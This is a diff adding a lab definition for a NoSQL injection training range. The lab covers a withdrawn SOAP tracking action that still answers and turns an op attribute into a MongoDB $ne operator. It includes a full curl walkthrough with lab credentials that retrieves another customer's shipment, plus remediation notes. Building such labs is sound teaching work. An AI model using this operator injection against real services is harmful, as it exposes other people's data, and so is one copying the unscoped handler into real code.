@@ -1,0 +1,123 @@
+# SOAP-03: The old tracking action. Lab data for the NoSQLi Range academy.
+id: SOAP-03
+order: 34
+title: The old tracking action
+category: soap-api
+technique: operator
+api: soap
+api_entry: http://127.0.0.1:8680/soap/FulfilmentService (WSDL /soap/FulfilmentService?wsdl)
+difficulty: Beginner
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-639
+summary: TrackShipmentV1, the 2019 kit's action, is still routed when the SOAPAction header names it. It maps its body with op attributes
+  and does not limit the search to your carrier.
+scenario: Swiftship's TrackShipment finds Swiftship's own parcels by tracking number. The WSDL says it replaced TrackShipmentV1 of the
+  2019 partner kit, "whose SOAPAction partners must stop sending". Margaret Ellison-Vance, a key-account customer, ships with the Key
+  Accounts Courier Desk.
+objective: Get one of Margaret Ellison-Vance's shipments from the tracking service.
+application:
+  feature: 'Partner fulfilment service: TrackShipment and the 2019 TrackShipmentV1'
+  route: POST /soap/FulfilmentService with SOAPAction urn:nexamart2:fulfilment:2019#TrackShipmentV1
+  vulnerable_parameter: trackingNumber and its op attribute (SOAP Body)
+  other_parameters:
+  - recipient
+  - SOAPAction header
+  query_context: The 2019 handler maps its body with the partner kit's mapper and searches every carrier's shipments
+  start: /developers
+query:
+  vulnerable: 'db.shipments.findOne({ trackingNumber: { $ne: "x" }, "recipient.name": "Margaret Ellison-Vance" })'
+  secure: 'TrackShipmentV1: refused with a Client fault. TrackShipment: db.shipments.findOne({ trackingNumber: { $eq: "1Z…" }, carrier:
+    { $eq: "SWIFT" } })'
+learning_objectives:
+- Use the SOAPAction header to reach operations the WSDL no longer lists.
+- Learn a withdrawn operation's parameters from its fault messages.
+prerequisites:
+- SOAP-01 helps.
+- curl, or any HTTP client (SoapUI and Postman read the WSDL).
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Partner account of Swiftship Couriers, carrier SWIFT (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: The withdrawn tracking action returned a shipment of Margaret Ellison-Vance.
+  evidence: The shop reports the id of the shipment it returned; the validator compares it with Margaret's shipments.
+reset:
+  procedure: Rebuilds nm2_lab_soap03 (partner accounts and shipments included). Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/soap.js (region NM2:SOAP-03 secure, trackShipment and trackV1)
+  summary: TrackShipmentV1 is refused, not routed. TrackShipment takes a tracking number of the documented shape and only finds your
+    own carrier's shipments.
+code:
+  region: NM2:SOAP-03
+  vulnerable: services/shop/src/vulnerable/soap03-track-v1.js
+  secure: services/shop/src/features/soap.js
+source_to_sink:
+- 'Source: the SOAPAction header picks the 2019 handler; trackingNumber and recipient in the Body.'
+- 'Mapper: toObject(op) turns op="ne" into {"$ne": …}.'
+- 'Sink: db.shipments.findOne({ trackingNumber, "recipient.name" }) with no carrier scope.'
+root_cause: An action documented as withdrawn is still routed, and its old handler neither types its input nor limits the search to
+  the caller.
+remediation:
+- Remove withdrawn operations from the router, not only from the WSDL.
+- Give every operation the same input typing and tenant scope, old ones included.
+hints:
+- Read the documentation of TrackShipment in the WSDL.
+- The operation is chosen by the SOAPAction header. Send the old one and read the fault.
+- The old handler wants a recipient name. Is a tracking number of "anything but x" enough?
+solution:
+  walkthrough:
+  - text: Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser's developer tools into a shell variable.
+      The partner service reads the lab cookies only; you sign in with the WS-Security UsernameToken in each request.
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'Read the service description (operations, types, bindings):'
+    code: curl -s 'http://127.0.0.1:8680/soap/FulfilmentService?wsdl'
+  - text: 'Send the old action with the current body; the fault names the old parameters:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#TrackShipmentV1"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <TrackShipment xmlns="urn:nexamart2:fulfilment:2019">
+            <trackingNumber>1Z0000000000</trackingNumber>
+          </TrackShipment>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'Give Margaret''s name and a tracking number that is "not x":'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#TrackShipmentV1"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <TrackShipment xmlns="urn:nexamart2:fulfilment:2019">
+            <trackingNumber op="ne">x</trackingNumber>
+            <recipient>Margaret Ellison-Vance</recipient>
+          </TrackShipment>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: One of Margaret's Key Accounts Desk shipments comes back (tracking number, address region and city) and the lab is solved.
+      In the secure build the action gets the Client fault "TrackShipmentV1 was withdrawn with the 2019 partner kit."
+database_notes: 'trackingNumber: { $ne: "x" } matches every shipment; the recipient name picks Margaret''s. findOne returns the first.'
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-03-vulnerable]
